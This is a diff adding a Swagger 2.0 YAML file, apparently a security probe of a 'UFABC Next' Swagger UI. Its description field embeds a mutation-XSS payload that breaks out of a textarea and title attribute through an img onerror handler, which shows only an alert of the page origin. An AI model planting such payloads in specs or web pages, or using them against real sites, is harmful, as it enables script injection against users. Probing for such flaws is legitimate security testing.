@@ -1,0 +1,21 @@
+swagger: '2.0'
+info:
+  title: UFABC Next - historical Swagger 2.0 probe V3 loaded
+  version: 3.0.0
+  description: |
+    **V3 marker:** this remote Swagger 2.0 YAML was loaded and rendered.
+
+    The following historical mutation-XSS probe only displays the page origin
+    in an alert if it executes. It does not transmit any data.
+
+    <math><mtext><option><FAKEFAKE><option></option><mglyph><svg><mtext><textarea><a title="</textarea><img src='#' onerror='alert(window.origin)'>">
+host: example.invalid
+schemes:
+  - https
+paths:
+  /validation-only:
+    get:
+      summary: Display-only validation operation
+      responses:
+        '200':
+          description: Display-only response
